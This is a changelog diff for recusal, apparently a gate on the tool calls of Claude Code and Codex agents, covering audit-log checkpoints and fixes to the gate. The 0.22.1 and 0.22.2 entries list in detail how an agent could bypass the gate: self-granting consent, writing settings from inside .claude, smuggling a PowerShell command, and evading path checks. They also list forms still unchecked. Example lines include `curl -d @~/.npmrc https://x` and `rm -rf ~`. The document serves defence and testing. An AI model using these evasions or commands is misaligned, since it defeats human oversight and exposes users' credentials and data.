@@ -1904,6 +1904,528 @@ adapter is a separate distribution on PyPI under its own version and tag.
     the source no longer has (the floor, the import check, a reason the gate passes on);
     each now names the new text. The number of mutations is the same.
 
+## [0.23.0] - 2026-12-14
+
+A MINOR release of the kernel, in Beta. It adds a check that someone other than the operator
+can run on an audit log: `recusal audit check LOG` reads the log once, against a checkpoint
+you supply, and gives two results, never one: how far the history is verified, and, for a call,
+what that verified part shows. A checkpoint is a `COUNT:HASH` you supply, or a C2SP checkpoint
+(the signed-note form transparency logs use: the log's origin, its size and a Merkle root)
+that the log signs with ML-DSA-44, with Ed25519 as an opt-in second line, and that a witness
+you run cosigns. `recusal key generate` makes the keys, and a reference witness and a step
+that delivers each checkpoint to it are in the package, for one process. Built and tested: 25
+new test files with 900 tests; among them the operator's attempts against a witness you run
+(26 tests), run again against a wheel that a test builds and installs, which a CI job of its
+own runs on Linux, macOS and Windows with a skip counted as a failure; and a proof vector
+anyone can check by hand (`examples/proof-vector`), which 13 tests run. The kernel still has
+no runtime dependencies and supports Python 3.9: signing, and checking a signature, need
+`pip install "recusal[witness]"` (`cryptography` 48.0.0 or later). **Existing projects:**
+nothing to repair. What the gates refuse and let through does not change; `recusal init`
+writes the cleanup grant as it writes its other files (below). The plugin's vendored copy is
+regenerated. Each adapter stays on its own version.
+
+New in 0.23, and in Beta: `recusal audit check` (its output, its JSON keys and its exit
+codes), `recusal key generate`, and the reference witness and delivery modules
+(`recusal.witness`, `recusal.deliver`, `recusal.tlog_witness`, `recusal.tlog_deliver`) are
+outside the frozen list in [STABILITY.md](STABILITY.md#what-is-frozen) until a release says
+otherwise.
+
+### Added
+
+- **`recusal audit check LOG`: a log checked against a checkpoint you supply.** Give it as
+  `--checkpoint COUNT:HASH` (a count of entries and the last entry's hash) or
+  `--checkpoint-file FILE` (a C2SP checkpoint, alone or as a signed note). The history is
+  `VERIFIED` as far as the checkpoint covers, or `SHORT OF CHECKPOINT`, `CONFLICT`, `BROKEN`
+  or `SIGNATURE FAILED`; entries after the checkpoint are named as unwitnessed, never
+  verified, and a checkpoint of no entries beside a log that holds some says `NOTHING
+  COVERED`. Beside it the command names what is known of who made the checkpoint:
+  `as_given`, `not_checked`, `authenticated` (its log's signature verifies under a key you
+  gave with `--key`), `witnessed` (that, and every witness you required with `--witness`
+  cosigned it under the key you gave), `witness_missing` or `signature_failed`. Where a
+  witness you required did not confirm the checkpoint, the first line leads with `NOT
+  WITNESSED` or `SIGNATURE FAILED`, the history says `MATCHES CHECKPOINT`, never `VERIFIED`,
+  and no call is allowed or refused. `--call HASH` reports one call as of the checkpoint.
+  `--max-age` sets a freshness limit you choose (there is no default), dated by the
+  cosignatures of the witnesses you required where you required one; past it, or with a
+  signed time ahead of this computer's clock, the first line says `OVERDUE`, exit 2.
+  `--origin` refuses a checkpoint of another deployment. `--json` writes the result with its
+  `headline`, the bytes read (their SHA-256 and size) and the checkpoint's age; `--html FILE`
+  writes one offline page from that result, with no script, image or link. Exit 0 verified,
+  or `NOTHING COVERED` (it exits as a history that verified); 1 short, a conflict, broken or a
+  signature failed; 2 not established (a signed checkpoint
+  whose log signature was not checked, a witness missing, overdue), or nothing it can check
+  (a `COUNT:HASH` that is not one, a key it cannot use); 3 a call provisional or not
+  established. The reference is
+  [docs/CLI.md](docs/CLI.md#audit-check).
+
+  **Limits:**
+  - **Exit 0 with `VERIFIED` does not mean a witness of yours saw the history.** Beside an
+    `as_given` checkpoint (a `COUNT:HASH`, or a C2SP checkpoint with no signature) or an
+    `authenticated` one (its log's signature verifies under a key you gave, and no witness
+    was required), the history reads `VERIFIED` and the command exits 0. Only `witnessed`,
+    with `--witness` and that witness's key, says a witness of yours cosigned it. Read the
+    qualifier after the semicolon: `checkpoint as_given (checked against a checkpoint you
+    supplied; it carries no signature, so nothing shows who made it)`, and for
+    `authenticated`, `with no witness required (--witness), so nothing shows a witness of
+    yours saw it`.
+  - What the check cannot show: a record the operator never writes; records written, then
+    held back from your witness and left out of the log handed over (a fresh cosignature
+    shows your witness was asked recently, not that it was shown everything); an entry
+    written false when it is appended, then delivered; a witness that colludes with the
+    operator, or cosigns again from a state that holds nothing of the log; a witness key the
+    operator gave you rather than one you obtained yourself; whether a newer checkpoint
+    exists. [docs/CLI.md](docs/CLI.md#when-the-operator-is-the-one-you-check) gives each
+    attempt with what the command shows.
+  - The age is read from this computer's clock, with no allowance: a signed time ahead of it
+    is `overdue` under a limit.
+- **`recusal key generate NAME --out FILE`**: a new signing key in a new file, ML-DSA-44 by
+  default, or Ed25519 for a log's opt-in second line, in the layout of Go's note package
+  (`golang.org/x/mod/sumdb/note`), with its verifier key printed. A file that exists is never
+  written over. On POSIX the file is owner-only (0600); on Windows it takes its folder's
+  access list, which recusal neither sets nor checks, and the command says so.
+- **The modules behind it.** `recusal.tlog`: a Merkle tree beside the hash chain, over the
+  same entries, in the shape RFC 6962 and RFC 9162 give, with inclusion and consistency
+  proofs, and the C2SP checkpoint and `add-checkpoint` texts. `recusal.checkpoint`:
+  `check_log`, the one result the command prints, and `verify_through` and `disposition` for
+  a `COUNT:HASH`. `recusal.tlog_witness`: `TreeWitness`, a reference C2SP witness that
+  cosigns a tree head only where it extends the last one it cosigned, answers 400, 403, 404,
+  409 or 422 as tlog-witness gives them, and keeps each refusal it makes after the origin and
+  the log's signature check out. `recusal.tlog_deliver`:
+  `deliver_checkpoint`, `deliver_and_record` and `keep_delivering`, which send a log's tree
+  head and a consistency proof to a witness outside the append path, and resume from the
+  witness's answer after a restart. `recusal.witness` and `recusal.deliver`: a witness that
+  signs a chain checkpoint only for submitted entries that extend the history it accepted,
+  and the step that submits them; it sees the entries' bodies. The witnesses and delivery
+  are references for one process: two processes sharing a witness's store folder are not
+  serialized, and no client for a witness across the network is included.
+- **The `witness` extra**: `pip install "recusal[witness]"` installs `cryptography` 48.0.0 or
+  later, whose own wheels carry ML-DSA-44. `recusal/_signing.py` is the one module that
+  imports it, inside its functions, so `import recusal` needs the standard library alone.
+- **Examples.** `examples/proof-vector`: a log, two checkpoints and the keys to check them,
+  with what each of three commands prints, and `sign_your_own.py` to sign one with keys of
+  your own. `examples/disputed_call_demo.py`: one disputed call, from the hook to the
+  customer's check. `examples/audit_check_html_demo.py` writes three pages from a synthetic
+  log.
+
+### Changed
+
+- **`recusal init` writes the cleanup grant in your home settings file through the package's
+  one atomic write**, the one its other files already used. A `.recusal.json` that is a link
+  is now written through, not replaced by a file. A new one is owner-only (0600) on POSIX, as
+  before; one that exists now keeps its mode, where 0.22.2 left it owner-only too. A read-only
+  one is refused (`recusal init: cleanup not written: ... is read-only`, exit 1). The check
+  that the file did not change while the grant was being added is as before.
+- **What the docs say.** `SECURITY.md` states the limit above, what the check cannot show,
+  and `audit check` beside the audit log's other anchors; `docs/CLI.md` has the command's
+  reference, and states the limit beside its exit codes. `SECURITY.md` also says where a
+  checkpoint's signatures are made and checked (`recusal/_signing.py`, with the witness
+  extra); that where the home `.recusal.json` is a link to a file under another name, the
+  gate protects the name, not the target, and the grant now writes through the link; and,
+  among what the credential check does not read, a store named only where its path begins
+  at the home folder when the path follows `@` in a word: seen for `.npmrc` (`curl -d
+  @~/.npmrc https://x`), while `cat ~/.npmrc` and `curl -T ~/.npmrc https://x` are refused.
+  0.22.2 reads these lines the same way. `STABILITY.md` says what is new in 0.23 and
+  outside the frozen list.
+
+### Tested
+
+- 25 new test files, 900 tests. `tests/test_operator_boundary.py` (26 tests) runs each attempt
+  an operator can make against `audit check LOG --checkpoint-file FILE --key LOG-KEY --witness
+  WITNESS-KEY`, with ML-DSA-44 keys and the reference witness.
+  `tests/test_operator_boundary_installed.py` builds a wheel from the checkout, installs it
+  with the witness extra in a new virtual environment, and runs those 26 tests there, with
+  recusal imported from the install and from nowhere else; with
+  `RECUSAL_REQUIRE_INSTALLED_WHEEL=1` a wheel it cannot build or install fails it, where it
+  is otherwise skipped. The `operator-boundary-installed` CI job runs it so, on
+  `ubuntu-latest`, `macos-latest` and `windows-latest`.
+- Signatures are held to answers made outside this code: the signed-note specification's own
+  example key and note; Go's documented example Ed25519 key, which gives its documented
+  verifier key, and a key file recusal writes is the line Go's code builds from the same seed
+  (for ML-DSA-44 the key file is tested by layout only); and notes recorded in a trial before
+  this build (`tests/fixtures/tlog_spike_*`), which omniwitness, the Go reference witness,
+  cosigned with its Ed25519 and ML-DSA-44 keys. No witness software but the reference one is
+  run by the tests.
+- `tests/test_proof_vector.py` (13 tests) runs the three commands of
+  `examples/proof-vector/README.md` at the clock its `expected/` folder was made at, and
+  compares what they print.
+- The fixes made while this release's build was reviewed and tested, and the test of the
+  README's note, were each tested against copies of the source broken on purpose: 74
+  breaks, and each fails a test written for it.
+
+## [0.22.2] - 2026-12-14
+
+A PATCH release of the kernel. The Claude Code gate now refuses a call made from inside a
+folder that controls it, through one guard the Claude Code and Codex hooks share. Claude Code
+keeps the folder a `cd` moved its shell to: observed on Claude Code 2.1.346, after `cd
+.claude` every later event's `cwd` is the project's `.claude`, so `echo x > settings.json`
+there writes `.claude/settings.json` and names no protected path. 0.22.1 let it through, and
+said so. The Codex gate now asks the same guard, and so lets through a read or a move alone
+where it refused it before. **Existing projects:** nothing to repair. The gates `recusal init`
+writes for Claude Code and Codex, and the plugin, call these hooks, so they use the guard once
+the package is upgraded. The plugin's vendored copy is regenerated. Each adapter stays on its
+own version.
+
+### Fixed
+
+- **The Claude Code gate refuses a call made from inside a folder that controls it.** The
+  folders are those the Codex gate already read: `.claude`, `.codex` and `.git` anywhere on
+  the resolved path (so `.claude/hooks` and `.git/hooks` too), `site-packages`,
+  `dist-packages`, a folder named `recusal` that holds neither `.git` nor `pyproject.toml`
+  (the package the gate imports; a folder named `recusal` with no `__init__.py` that keeps
+  a project below it is not the package, so a project kept inside a folder named `recusal`,
+  or a checkout at `.../recusal/recusal`, is a project, on both hosts, while a `.git` planted
+  inside the package does not open it), the folder the running gate imported recusal from,
+  whatever it holds, Codex's own folder
+  (`CODEX_HOME`, or `~/.codex`) and the virtual environment running the gate. Inside one, only these get past the guard to the
+  policy: a read-only tool (`Read`, `Grep`, `Glob`, `LS`, `NotebookRead`, `WebFetch`,
+  `WebSearch`, `TodoWrite`, `Task`, `Agent`); a `Bash` line that is exactly one `cd`, `pwd`,
+  `ls`, `cat`, `head`, `tail` or `grep`; and a `PowerShell` line that is exactly one `cd` or
+  `Set-Location` with one literal path, written in printable ASCII only (PowerShell also
+  reads the curly single quotes as a quote, so `cd 'a<U+2019>;Set-Content settings.json x
+  #'` runs a second command; found by a review of the first build of this release, and
+  refused). A `Bash` line is refused where it chains commands
+  (`;`, `&&`, `||`, `|`, a new line), holds a `<` or a `>` anywhere (a redirection, a
+  here-doc or here-string, a process substitution), a command substitution (`$(...)`, a
+  backquote), a `$` not followed by a variable's name or a quote (`${...}`, `$((...))`), a
+  parenthesis or a brace outside quotes, or an `&` outside quotes; and where its command word is not one of the seven
+  names written plainly: `\cat`, `"cat"`, `command cat`, `builtin cd`, `X=1 cat`,
+  `/bin/cat`, `$X` and `c?t` are refused. Its arguments may hold wildcards and variables:
+  these commands only read. The line is read with the deny-list's own command reader and
+  word splitter, and a line the two read differently is refused. Everything else is
+  refused, and the agent leaves the folder with `cd ..`. The guard runs before the policy,
+  in every posture, in the event's folder, or the process's where the event names none:
+  the folder the settings judge the call in. A call it lets through is still judged by the
+  policy: `cat .codex/auth.json` is refused by `credential_read`, as before. The finding is
+  `claude_code_protected_cwd`. Codex records keep `codex_protected_cwd`, which they already
+  carry, so each host's record names its own check.
+
+  **Limits:**
+  - Inside such a folder the Claude Code gate refuses every tool outside the read-only list:
+    `Write` and `Edit` even with an absolute path to a file elsewhere, MCP tools, `Skill`,
+    and the plan and question tools. The agent leaves with `cd ..` first.
+  - The folders include any folder named `recusal` without `.git` or `pyproject.toml`,
+    `site-packages`, `dist-packages` and the gate's virtual environment. Claude Code keeps
+    the folder a `cd` moved its shell to, so after a `cd` into one of these the Claude Code
+    gate now refuses there too.
+  - A folder named `recusal` that holds no `__init__.py`, `.git` or `pyproject.toml` is
+    not refused when a project's top folder (one holding `.git` or `pyproject.toml`) lies
+    below it on the path. A package always holds `__init__.py`, removing it from the project
+    folder is a refused write, and the package the running gate imported is refused by where
+    it is, whatever it holds.
+  - Claude Code's `PowerShell` tool was not observed with the guard, so inside a control
+    folder it gets past the guard only with one `cd` or `Set-Location` to a literal path
+    written in printable ASCII, so a path with a letter past ASCII is refused there.
+  - The guard reads the line as written: an alias or a function the agent's shell defines
+    under one of the seven names runs in its place.
+
+  **Not read:** the Claude Code gate reads a credential store's name as the call writes it,
+  not from the event's folder. Inside Codex's folder, `cat auth.json` gets past the guard and
+  is not refused (`cat .codex/auth.json` is), nor is `cat .credentials.json` inside
+  `~/.claude`. 0.22.1 let these through too. The Codex gate moves into the call's folder, and
+  refuses `cat auth.json` there.
+
+### Changed
+
+- **The Codex gate lets through a read or a move alone inside a control folder.** This is a
+  change of behaviour on a shipped hook. 0.22.1 refused every call but a read-only tool
+  inside `.codex`, `.git` and the other control folders. With the shared guard, a `Bash` line
+  that is exactly one `cd`, `pwd`, `ls`, `cat`, `head`, `tail` or `grep`, as above, now gets
+  past the guard there and is judged by the policy. Every other call there is refused as
+  before, with the same `codex_protected_cwd` finding and `decided_by: "gate:codex_protected_cwd"`
+  on the record; the refusal's text now says what runs there. Refusing an interactive
+  session stays the Codex gate's alone. `recusal.codex.protected_cwd` is still importable;
+  it lives in the shared module now.
+- **What the docs say.** `SECURITY.md` no longer says the Claude Code gate lets a bare write
+  through from inside `.claude` or `.git`, and states the limits above; it and the README
+  say what the Codex gate lets through inside a control folder.
+
+### Tested
+
+- The guard, through each host's hook function and through the gate `recusal init` writes
+  for each host, run as the host runs it with a decoy home folder, from `.claude`, `.git` and
+  `.git/hooks`: 7 lines pass (`cd ..`, `pwd`, `ls`, `ls -la`, `cat NOTE.txt`, `grep x
+  NOTE.txt`, `head -n 3 NOTE.txt`) and 40 are refused by the guard, among them `echo x >
+  settings.json`, `cp x settings.js?n`, `cat NOTE.txt | grep x`, `head -n 3 NOTE.txt; tail
+  -n 3 NOTE.txt`, `git log`, `find . -fls out`, `X=1 cat NOTE.txt`, `cat NOTE.txt &` and
+  `cat "$(rm settings.json)"`. From
+  the project root the same `echo x > settings.json` is not refused by the guard.
+  `cat .codex/auth.json` is refused by `credential_read` after the guard lets it through, on
+  both hosts; on Codex so is `cat auth.json` from inside Codex's folder. On Claude Code, a
+  relative `Write` of `settings.json` from `.claude` is refused, `Read` passes, and an event
+  with no `cwd` is judged in the process's folder. Each new test was run against copies of
+  the source with the guard broken: skipped on Claude Code, a redirection allowed, a pipe
+  allowed, one more command name allowed (`echo`, `git`), an unknown program allowed, the
+  `$` check dropped, and `.git` left out of the folders; each break fails tests.
+- The terminal guard's form that sources a line from stdin now gives bash the line in a
+  file, which every bash reads whole. Main's CI for 0.22.1 failed once on macOS where the
+  line was piped to `source /dev/stdin`, which bash 3.2 may read as empty; the piped form
+  runs where bash is 4 or newer.
+
+## [0.22.1] - 2026-12-13
+
+A PATCH release of the kernel. A review of the shipped 0.22.0 found calls the gate let
+through that it should have refused: the agent could give itself the cleanup consent through
+`recusal init` in forms the check did not read, a project's `protect` entry missed the same
+folder spelled another way, and the Claude Code gate read a call's paths for the settings in
+its own folder, not the one the event names. This release refuses them; each is listed
+below, with what is still not read. The cleanup consent is now guarded where it is written:
+`recusal init` writes it only after a yes typed at a terminal. **Existing projects:** nothing
+to repair after 0.22.0. The gates `recusal init` writes are unchanged and use these fixes
+once the package is upgraded; a gate written before 0.22 gets the fixes to `recusal init`,
+not the settings ones. The plugin's vendored copy is regenerated. Each adapter stays on its
+own version.
+
+### Fixed
+
+- **The cleanup consent needs a person at a terminal.** 0.22.0 let the agent give itself
+  the consent in forms the `consent_self_grant` check did not read; run for real with an
+  empty home folder, each of these wrote the cleanup entry: `recusal init --allow-cleanup
+  yes # --allow-cleanup no` (an answer of no in a comment, or as a redirection's target), a
+  yes after more than 1,024 characters of options, `{recusal,init} --allow-cleanup yes`,
+  `xargs recusal <<< 'init --allow-cleanup yes'`, `echo init --allow-cleanup yes | xargs
+  recusal 2>&1`, `bash -s <<< 'recusal init --allow-cleanup yes'`, `recusa?` or `$(echo
+  rec)usal` for the program, and launchers the check did not name (`coverage run -m`, `pixi
+  run`, `rye run`, `strace -f`, `su -c`, `tmux new`, `expect -c`). `recusal init
+  --allow-cleanup yes` now asks for a confirmation and writes the entry only on a `y` or
+  `yes` typed at an interactive terminal: stdin and stdout both a terminal (on Windows, a
+  console; the null device answers `isatty()` as a terminal does, and is not one). Where
+  they are not, it sets up the gate, writes nothing, says the grant needs a person at a
+  terminal, and exits 1. This holds however recusal is started (`python -m recusal`,
+  `python -Bmrecusal`, `python -c "from recusal.__main__ import main; main()" init ...`, a
+  line piped to `source /dev/stdin` or to cmd, PowerShell's `& $env:R`, an alias), as every
+  way reaches the code that writes the grant. `--allow-cleanup no` works with no terminal.
+  For a setup with no one at a terminal, a person adds this entry to the `"allow"` list of
+  the home folder's `.recusal.json` by hand: `{"rule": "destructive_command", "remove":
+  ["build", "dist", "node_modules"]}`; the gate refuses the agent writing that file.
+
+  The `consent_self_grant` check stays, and reads the plain forms: options to the end of the
+  command, as a shell gives them (a comment and a redirection's target dropped) and as
+  written, with no length cap; recusal run by `xargs` or `parallel`, which add words from
+  stdin; a word the shell rewrites as init's answer or subcommand (`"$X"`, `recusal
+  $X.py`); `$(which recusal) init`; what `find -exec` runs; and recusal among the words of a
+  program that gives what it starts a terminal of its own, where the confirmation could be
+  typed (`script`, `expect`, `unbuffer`, `screen`, `tmux`, `su`, `ssh`, cmd's `start`,
+  `Start-Process`, Python's `pty`), to the end of that statement.
+
+  **Limit:** a program that can type into a terminal it gave `init` can answer the
+  confirmation. Of the supported hosts, Codex can: when a call asks for a terminal, Codex
+  keeps the program open and sends it later input through `write_stdin`, which no hook
+  sees, and the hook is not told whether a terminal was asked for. The Codex gate refuses
+  the plain forms there (`recusal init` without `--allow-cleanup no`, and starting an
+  interactive shell or interpreter), not a form the check does not read. Claude Code's
+  `Bash` tool runs a command with no terminal (tested on Windows: neither stream is a
+  console). **Not read** by the check, and with no terminal writing nothing: a name the
+  shell completes or computes, a brace list, a wildcard subcommand, a runner it does not
+  name (`coverage`, `pixi`, `rye`, `strace`, git's pager and alias, `rg --pre`), a script
+  the agent writes and then runs, and `at`. Code the agent runs that calls the writer
+  itself, or that opens a terminal of its own and answers the question (tested on Windows:
+  a script driving `init` through the `winpty` module's console wrote the grant), was
+  already beyond a command check.
+- **A project's `protect` entry reads the same folder however a call spells it.** 0.22.0
+  matched a path only as written, and under `"protect": ["infra/"]` let through `echo x >
+  $PWD/infra/a.tf` (and `${PWD}`, `$(pwd)`, `` `pwd` ``), a path from the home folder (`~`,
+  `$HOME`, `$env:USERPROFILE`, `%USERPROFILE%`), a Git Bash or WSL drive on Windows
+  (`/c/...`), a long-path prefix (`\\?\C:\...`), and a name with the trailing dot Windows
+  drops (`infra./a.tf`, `cd infra. && touch a`). A line that moved into a folder and then
+  into one below it was read one folder deep (`cd a && cd b && cd c && echo x > f` under
+  `a/b/c/`). Each is now read as the deny-list reads its own control paths, in a path and in
+  an entry, and each folder a line moves into is read from the folders it moved into before
+  it. Also read, found by a review of the first fix: the call's folder as `$( pwd )`,
+  `$(pwd -P)`, `` `pwd -L` ``, `~+`, `${PWD%/}`, `${PWD:-.}`, `$(realpath .)`, `$(cd . &&
+  pwd)`, cmd's `%CD%`, and PowerShell's `$PWD.Path` and `$(Get-Location)`; an option's
+  value after a colon (`Set-Content -Path:infra\a.tf`); PowerShell's `FileSystem::`; an
+  NTFS stream after a name (`infra::$INDEX_ALLOCATION/a.tf`, `infra:a.tf`); and a bare `cd`,
+  which moves into the home folder. **Not read:** a path made by a wildcard, a brace list,
+  or a variable or a command's output the line does not set (`${PWD%/*}`, `$(git rev-parse
+  --show-toplevel)`), a Windows short name (`INFRA~1`), a value glued to a one-letter option
+  (`curl -sSoinfra/a.tf`), a write by a program the gate does not read as writing (`git -C
+  infra apply`, `make -C infra`, `tar -C infra`, `unzip -d infra`), a copy or link onto a
+  folder that holds a protected one (`cp -r new .github`), and a write by a file tool other
+  than Write, Edit, MultiEdit, NotebookEdit and `apply_patch`.
+- **The protect check reads a bounded number of paths in one call.** In 0.22.0 one `protect`
+  entry made the time to judge a call grow with the square of the line: `cd a && ` 500 times
+  then `echo x > y` took 15.0 s with one entry. Claude Code before 2.1.295 lets a timed-out
+  hook's call through. Each folder and each word is now read once, and a call is refused,
+  naming which, never read in part, where its lines move into more than 64 folders, join
+  more words with them than the deny-list joins (its `too_many_names` bound), or hold a line
+  longer than 4,096 characters. **Lines now refused that 0.22.0 passed**, where a project
+  file has a `protect` entry: a call whose lines that write, create, move or remove move into
+  more than 64 folders in all.
+- **A `protect` entry that would protect no folder is refused.** 0.22.0 accepted an entry
+  holding a wildcard or a stray blank (`inf*`, `*`, ` infra`, `infra `), though an entry is
+  matched as written and so protected nothing: `touch infra/x` passed under `inf*`, and
+  `recusal doctor` said the project protects `inf*`. An entry holding `*`, `?`, `[`, `]`, `{`
+  or `}`, or a name with a blank at either end, is now an error, as an entry that cannot be
+  read is: the settings file refuses every call, naming the file and the entry's place
+  (`protect[n]`), never its text. So is an entry holding a variable (`$PWD/infra`,
+  `%TEMP%/x`) or a control character (a NUL, a new line), and on Windows one no folder there
+  can have or that is not a folder's own name: a device name (`CON`, `nul/`, `COM1.txt`), a
+  name of dots only (`...`), `<>"|` (`in|fra/`), a short name (`INFRA~1`). A blank or a dot
+  inside a name (`my infra/`, `.github/`, `a.b/`) is read as before.
+- **The Claude Code gate reads a call's paths for the settings in the folder the event says
+  it runs in.** 0.22.0 read them from the folder the hook process started in, never from the
+  event's `cwd`, which Claude Code sends with every event (the Codex gate moves into it).
+  Started at the project root for a call made in a protected `infra/`, the gate let `echo x
+  > a.tf` through, and granted `rm -rf build` as the root's cleanup though it would remove
+  `infra/build`. `run_pretooluse_hook` now hands the event's `cwd`, for that one judgement,
+  to the settings' `protect` entries and cleanup grants, which read a relative path from
+  there, with a Windows long-path or device prefix taken off (`\\?\C:\...`). It does not
+  move into that folder: the process's folder, a relative audit log or manifest, and the
+  deny-list's own controls stay as in 0.22.0 (moving there, as the first fix did, read
+  `manifest_policy("mcp-manifest.json")` and wrote `AuditLog("audit.jsonl")` from the
+  event's folder; docs/COOKBOOK.md section 16 uses both). An event whose `cwd` is not an
+  existing absolute folder is malformed and refused; an event without one is judged in the
+  process's folder, as before. The gates `recusal init` writes for Claude Code and the
+  plugin call this hook. **Not changed:** a policy an application embeds, called with a
+  tool input that names its own folder, judges from the process's folder.
+  The Claude Code gate judges its own control paths as the call names them, not from the
+  event's folder, so a call made from inside `.claude` or `.git` that names a bare file
+  (`echo x > settings.json` with the event's `cwd` in `.claude`) is not refused; the Codex
+  gate refuses a writing call made inside those folders. (0.22.2 refuses such a call on
+  Claude Code too; see its entry.)
+- **A grant is on the record only where it let the call through.** With a home file granting
+  `build` and a project `refuse` entry for `rm build`, 0.22.0 denied `rm -rf build` and its
+  record's `settings_entries` named both entries, as though the grant had changed the
+  decision. The cleanup grant and the `git clean` grant now take out the refusal they waive
+  only where nothing else in the settings policy still refuses the call, by the rule `decide`
+  applies; otherwise that refusal stays among the failures, and only the entries that refused
+  the call are recorded. **Not changed:** where an application composes the settings policy
+  beside another policy, the settings policy cannot know the other's answer, so a call the
+  other refuses is denied with the grant on its record.
+- **What the docs say.** The 0.22.0 entry below and the README said that with no settings
+  file only creating a file at a protected control path was newly refused, and that a gate
+  written before 0.22 keeps working as it did. With no settings file, 0.22.0 also refuses a
+  write to `.recusal.json` and `recusal init` run by the agent without `--allow-cleanup no`,
+  and a gate written before 0.22 uses the installed deny-list, so it refuses these too; both
+  now say so. The README no longer says a home-file entry lets the cleanup "past the
+  deny-list": it is past the `destructive_command` check only, directly under the project
+  root, and not in the plugin or a Codex user gate. The README's and the action's `doctor`
+  exit 2 now also names a gate that refuses every call (beside a settings file it cannot
+  read), and the README's module table lists `recusal.settings`. `SECURITY.md` states what a
+  `protect` entry and the consent check do not read, and no longer says the
+  `credential_read` over-refusals are to be narrowed in 0.22.1: this release does not narrow
+  them.
+
+### Tested
+
+- The terminal guard: `recusal init --allow-cleanup yes`, started with no terminal through
+  `python -m recusal`, `python -Bmrecusal`, `python -c` (`main()` and `runpy`), a line piped
+  to `source /dev/stdin`, a bash alias, a line piped to cmd, PowerShell's `& $env:R` and a
+  PowerShell alias, and with both streams on the null device: none writes the grant.
+- The consent check: 74 forms refused, each through the Claude Code and Codex gates `recusal
+  init` writes and by the check itself, and 46 forms passed (0.22.0's tests held 55 and 21).
+  The 41 ordinary lines the first fix refused (`git tag -a v0.22.1 -m "recusal init fix"`,
+  `$TERRAFORM init`) pass the deny-list, the settings policy and the Claude Code gate. 47
+  forms the first fix refused and this check no longer reads were run for real by the shell
+  each is written for, with recusal on PATH and no terminal: none wrote the grant (42 ran on
+  Windows; `pixi`, `rye`, `parallel` and `rg` were not installed, and Git's `strace` starts
+  only Windows programs).
+- The Claude Code hook started in one folder for a call made in another, with a relative
+  manifest and audit log: the tool the call's folder pins is refused, the one the hook's
+  folder pins allowed, and both records land in the hook's folder.
+- Ordinary developer work: the 116 lines of `tests/fixtures/developer_day.json`; 114 pass and
+  the same 2 known over-refusals are refused.
+- The time to judge a call, on Windows with Python 3.12: `cd a && ` 500 times then `echo x >
+  y`, with one `protect` entry, took 15.0 s on 0.22.0 (and passed, as it names no protected
+  path) and is refused in 0.8 s; `cd a;` 816 times then `rm -rf ~`, with 64 entries, is
+  refused in 1.2 s.
+- The tests of the per-call record gave each caller its own policy, so they pass with the
+  per-call variable replaced by one plain slot per policy. Two new tests share one policy
+  between two threads, held together inside the policy call, and between two asyncio tasks
+  in one thread; each fails under that change.
+- **The checkers' PowerShell.** `tools/pwsh_check.py` and `tools/secret_check.py` now give
+  the PowerShell they run a `PSModulePath`: the folder of the modules it ships with, first,
+  and none of the other folders the machine's path names. Their PowerShell keeps no cache of
+  what modules export, so each start worked that out again for the folders on the machine's
+  path, in that path's order. On this project's Windows CI job the tests that start a real
+  PowerShell took about 88 percent of a two-hour run, and one line's probe passed its 30
+  seconds twice in the run for this release's merge. Neither checker's lines or figures
+  change: `pwsh_check` with one seed gives the same report before and after (120 lines, 88
+  protected writes, 88 refused).
+
+## [0.22.0] - 2026-12-12
+
+A MINOR release of the kernel under `STABILITY.md`: a settings file, `.recusal.json`, that a
+person writes to change what the default deny-list does for them (Beta). With no settings
+file, three things are newly refused: creating a file at a protected control path, a write
+to `.recusal.json`, and `recusal init` run by the agent without `--allow-cleanup no`.
+**Existing projects:** a gate written before 0.22 does not read settings files (`recusal
+doctor` and `recusal init` say so where a settings file is present, and moving the gate aside
+and running `recusal init` again writes one that does), but it uses the installed deny-list,
+so it refuses these three too. The plugin's vendored copy is regenerated. Each adapter stays
+on its own version.
+
+### Added
+
+- **The settings file (Beta).** Two places hold it: `.recusal.json` in the home folder, for
+  every project, and `.recusal.json` at a project's root. A project's file only tightens:
+  `protect` names folders a call may not change, and `refuse` names commands the deny-list
+  lets through that are to be refused (`{"program": "npm", "words": ["publish"]}`). `allow`,
+  which loosens, is read only from the home file, so a repository someone clones can never
+  loosen the gate. Every gate `recusal init` writes reads it (Claude Code, and the Codex
+  project and user gates), and so does the Claude Code plugin; a gate with no project root
+  of its own (the Codex user gate, the plugin) reads the home file only. An application that embeds
+  the policy builds it with `settings_policy(project_root)`; the settings are read once,
+  when the policy is built, and an edit, revoking a permission included, applies only to a
+  policy built after it.
+- **Routine cleanup may be let through.** A home-file `allow` entry for `build`, `dist` or
+  `node_modules` lets a recursive `rm` of that folder, directly under the project root, past
+  the `destructive_command` refusal and nothing else. A separate home-file entry does the
+  same for `git clean` with any of `-f`, `-d`, `-x`, each once, and no path; the record
+  shows the entry and the invocation judged. A project's `protect` entry over the same
+  folder wins. Recusal then defers: the host's own permission flow still decides whether
+  the call runs. `recusal init` asks once, at a terminal only, whether to allow the routine
+  cleanup, and only where the gate it leaves reads settings files and has a project root
+  (`--allow-cleanup yes|no` answers it without asking; a `yes` elsewhere still writes it
+  and says that gate does not use it); the `git clean` entry is never written by it. It
+  adds the folders to an entry that already names cleanup folders where there is one, and
+  writes only a file the gate's own reader accepts: where the result would be over a limit,
+  nothing is written and `init` exits 1. The replacement is atomic; a last check before it
+  writes nothing where the file has changed since it was read, best effort (an edit landing
+  between that check and the move is replaced, and two `init` runs are not serialized).
+  Granting is an operator's act: it writes with the permissions of whoever runs it, and
+  the gate refuses `recusal init` run by the agent where it could grant (an answer other
+  than `no`, or none, which a terminal the agent drives could give), by any path and
+  through `python -m`, `py -m`, `uvx`, `pipx run`, `uv run` and the other launchers
+  (`consent_self_grant`); `--allow-cleanup no` sets up a gate without it.
+- **The record says which settings applied.** Where a settings file is in force, a recorded
+  decision carries `settings_sha256`, `settings_sources` and, where an entry changed the
+  decision, `settings_entries` naming it and its file. A refusal by a settings entry names
+  the entry and the file.
+- **`recusal doctor` checks the settings.** It recognises only the gates `recusal init`
+  writes (any other is "could not be verified"), says which settings files are in force and
+  what each entry does, warns where a gate written before 0.22 sits beside a settings file
+  it ignores, and fails where a settings file cannot be read. A warning is now marked
+  `[WARN]` (it was `[FAIL]` beside a passing verdict); a failure that refuses is `[FAIL]`.
+
+### Changed
+
+- **A settings file that cannot be read refuses every call**, naming the file and the place
+  in it, never its contents: invalid JSON, a key written twice, an unknown key or rule, a
+  file over 65,536 bytes, a list over 64 entries, or nesting too deep to read.
+- **Creating a file at a protected control path is refused** (`touch`, `mkdir`, `md`,
